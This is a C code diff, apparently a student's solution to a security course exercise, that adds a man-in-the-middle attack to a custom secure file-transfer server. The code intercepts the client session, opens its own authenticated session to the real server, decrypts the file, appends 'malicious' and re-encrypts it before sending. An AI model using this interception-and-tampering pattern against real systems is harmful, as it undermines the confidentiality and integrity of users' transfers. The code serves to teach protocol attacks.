@@ -989,20 +989,131 @@ int server_secure_transfer( char *privfile, char *pubfile, char *real_address, u
 				/* Do the protocol, receive file, shutdown */
 				if (real_address != NULL) {
 					/*** Start: YOUR CODE - for server spoofing ***/
-					printf("Does not support MIMT yet");
-					exit(1);
+					//printf("Does not support MIMT yet.");
+					//exit(1);
 
 					printf("MITM: Intercepted client connection.\n");
 
 					// Step 1: Establish a secure session with the client
+					unsigned char *client_key = NULL;
+					server_protocol(newsock, pubfile, privkey, &client_key);
 
 					// Step 2: Establish a separate secure session with the real server
-
+					unsigned char *server_key = NULL;
+					
+					// get real server address and port
+					char *split = strchr(real_address, ':');
+					if (split == NULL) { // if invalid server address
+						close(newsock);
+						continue;
+					}
+					
+					// parse IP and port
+					char server_ip[256];
+					int address_len = split - real_address;
+					strncpy(server_ip, real_address, address_len);
+					server_ip[address_len] = '\0';
+					unsigned short server_port_num = atoi(split + 1);
+					
+					// connect to real server
+					int server_socket = connect_client(server_ip, server_port_num);
+					if (server_socket < 0) { // if failed to connect
+						close(newsock);
+						continue;
+					}
+					
+					client_authenticate(server_socket, &server_key); // authenticate with real server
+					
 					// Step 3: Receive file from client, modify it, and send to server
-
-
-
-
+					
+					// receive the FILE_XFER_INIT message from client
+					ProtoMessageHdr hdr;
+					char block[MAX_BLOCK_SIZE];
+					unsigned char plaintext[MAX_BLOCK_SIZE];
+					unsigned int outbytes;
+					
+					wait_message(newsock, &hdr, block, FILE_XFER_INIT); // wait for FILE_XFER_INIT message
+					
+					// forward FILE_XFER_INIT to real server
+					send_message(server_socket, &hdr, block);
+					
+					// get file info
+					struct rm_cmd *tmp = (struct rm_cmd *)block;
+					
+					// store file content
+					unsigned char *file_content = NULL;
+					unsigned long total_size = 0;
+					int done = 0;
+					
+					// receive all data from client
+					while (!done) { // loop until done
+						get_message(newsock, &hdr, block);
+						
+						if (hdr.msgtype == EXIT) { // if EXIT message
+							done = 1;
+							break;
+						}
+						else if (hdr.msgtype == FILE_XFER_BLOCK) { // if FILE_XFER_BLOCK
+							if (decrypt_message((unsigned char *)block, hdr.length, client_key, plaintext, &outbytes) != 0) { // if failed to decrypt
+								break;
+							}
+							
+							// get the plaintext message
+							file_content = realloc(file_content, total_size + outbytes);
+							memcpy(file_content + total_size, plaintext, outbytes);
+							total_size += outbytes;
+						}
+					}
+					
+					// append the word "malicious" to the file content
+					const char *malicious_str = "malicious";
+					unsigned int malicious_length = strlen(malicious_str);
+					file_content = realloc(file_content, total_size + malicious_length);
+					memcpy(file_content + total_size, malicious_str, malicious_length);
+					total_size += malicious_length;
+					
+					// send modified file
+					unsigned long sent = 0;
+					while (sent < total_size) { // loop until all data sent
+						unsigned int block_size;
+						if (total_size - sent > BLOCKSIZE) {
+							block_size = BLOCKSIZE;
+						} else {
+							block_size = total_size - sent;
+						}
+						
+						// encrypt the data
+						char outblock[MAX_BLOCK_SIZE];
+						unsigned int encrypted_len;
+						encrypt_message(file_content + sent, block_size, server_key, (unsigned char *)outblock, &encrypted_len);
+						
+						// send to server
+						hdr.msgtype = FILE_XFER_BLOCK;
+						hdr.length = encrypted_len;
+						send_message(server_socket, &hdr, outblock);
+						
+						sent += block_size;
+					}
+					
+					// send EXIT message to server
+					hdr.msgtype = EXIT;
+					hdr.length = 0;
+					send_message(server_socket, &hdr, NULL);
+					
+					// wait until server's EXIT message is recieved
+					wait_message(server_socket, &hdr, block, EXIT);
+					
+					// send EXIT message back to client
+					hdr.msgtype = EXIT;
+					hdr.length = 0;
+					send_message(newsock, &hdr, NULL);
+					
+					// at this point, attack was successful
+					
+					// free up memory and close sockets
+					free(file_content);
+					close(server_socket);
+					
 					/*** End: YOUR CODE - for server spoofing ***/
 				} else {
 					// Normal server operation
